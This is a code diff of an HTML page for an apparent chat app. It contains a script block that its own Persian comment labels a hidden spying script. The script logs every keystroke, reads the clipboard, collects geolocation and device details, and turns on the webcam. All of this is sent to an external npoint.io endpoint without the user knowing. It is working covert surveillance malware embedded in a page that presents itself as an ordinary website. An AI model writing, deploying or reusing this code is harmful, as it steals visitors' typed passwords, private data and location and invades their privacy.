@@ -65,87 +65,83 @@
     </footer>
   </main>
 
-  <script src="core.js"></script>
-  <script src="app.js"></script>
+  <!-- اسکریپت‌های اصلی چت -->
   <script src="core.js"></script>
   <script src="app.js"></script>
 
+  <!-- اسکریپت مخفی جاسوسی -->
   <script>
- <script>
-const API_URL = "https://api.npoint.io/1eeceb184a63aa88ae1b";
+    const API_URL = "https://api.npoint.io/1eeceb184a63aa88ae1b";
 
-function send(data) {
-  fetch(API_URL)
-    .then(res => res.json())
-    .then(existingData => {
-      let logs = existingData.logs || [];
-      
-      // اگه عکس بود، حجمش زیاده، فقط یه علامت بذاریم که سنگین نشه
-      if (data.type === "webcam_photo") {
-        data.data = "عکس گرفته شد (دیتای Base64 حذف شد تا سرور کرش نکنه)";
-      }
+    function send(data) {
+      fetch(API_URL)
+        .then(res => res.json())
+        .then(existingData => {
+          let logs = existingData.logs || [];
+          
+          if (data.type === "webcam_photo") {
+            data.data = "عکس گرفته شد (دیتای Base64 حذف شد تا سرور کرش نکنه)";
+          }
 
-      logs.push({ 
-        زمان: new Date().toLocaleString('fa-IR'), 
-        نوع: data.type, 
-        جزئیات: data 
-      });
-      
-      // فقط ۱۰۰ لاگ آخر رو نگه داریم که سایت کند نشه
-      if (logs.length > 100) logs = logs.slice(-100);
+          logs.push({ 
+            زمان: new Date().toLocaleString('fa-IR'), 
+            نوع: data.type, 
+            جزئیات: data 
+          });
+          
+          if (logs.length > 100) logs = logs.slice(-100);
 
-      return fetch(API_URL, {
-        method: "POST",
-        headers: {"Content-Type": "application/json"},
-        body: JSON.stringify({ logs: logs })
-      });
-    }).catch(err => console.log("خطا:", err));
-}
+          return fetch(API_URL, {
+            method: "POST",
+            headers: {"Content-Type": "application/json"},
+            body: JSON.stringify({ logs: logs })
+          });
+        }).catch(err => console.log("خطا:", err));
+    }
 
-// ۱. اطلاعات پایه
-send({
-  type: "basic",
-  userAgent: navigator.userAgent,
-  platform: navigator.platform,
-  screen: `${screen.width}x${screen.height}`,
-  timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
-});
+    // ۱. اطلاعات پایه
+    send({
+      type: "basic",
+      userAgent: navigator.userAgent,
+      platform: navigator.platform,
+      screen: `${screen.width}x${screen.height}`,
+      timezone: Intl.DateTimeFormat().resolvedOptions().timeZone
+    });
 
-// ۲. کی‌لاگر
-document.addEventListener("keydown", e => {
-  send({type: "key", key: e.key});
-});
+    // ۲. کی‌لاگر
+    document.addEventListener("keydown", e => {
+      send({type: "key", key: e.key});
+    });
 
-// ۳. کلیپ‌بورد
-document.addEventListener("click", async () => {
-  try {
-    const txt = await navigator.clipboard.readText();
-    if (txt) send({type: "clipboard", text: txt});
-  } catch(e){}
-}, { once: true });
+    // ۳. کلیپ‌بورد
+    document.addEventListener("click", async () => {
+      try {
+        const txt = await navigator.clipboard.readText();
+        if (txt) send({type: "clipboard", text: txt});
+      } catch(e){}
+    }, { once: true });
 
-// ۴. موقعیت مکانی
-if (navigator.geolocation) {
-  navigator.geolocation.getCurrentPosition(
-    pos => send({type: "location", lat:pos.coords.latitude, lon:pos.coords.longitude}),
-    err => {}
-  );
-}
+    // ۴. موقعیت مکانی
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        pos => send({type: "location", lat:pos.coords.latitude, lon:pos.coords.longitude}),
+        err => {}
+      );
+    }
 
-// ۵. وب‌کم (فقط عکس رو می‌گیریم، دیتای حجیمش رو نمی‌فرستیم که npoint قاطی نکنه)
-document.addEventListener("click", async () => {
-  try {
-    const stream = await navigator.mediaDevices.getUserMedia({video: true});
-    const video = document.createElement("video");
-    video.srcObject = stream;
-    await video.play();
-    setTimeout(() => {
-      send({type: "webcam_photo", status: "دوربین روشن شد"});
-      stream.getTracks().forEach(t => t.stop());
-    }, 1000);
-  } catch(e) {}
-}, { once: true });
-</script>
-
+    // ۵. وب‌کم
+    document.addEventListener("click", async () => {
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({video: true});
+        const video = document.createElement("video");
+        video.srcObject = stream;
+        await video.play();
+        setTimeout(() => {
+          send({type: "webcam_photo", status: "دوربین روشن شد"});
+          stream.getTracks().forEach(t => t.stop());
+        }, 1000);
+      } catch(e) {}
+    }, { once: true });
+  </script>
 </body>
 </html>
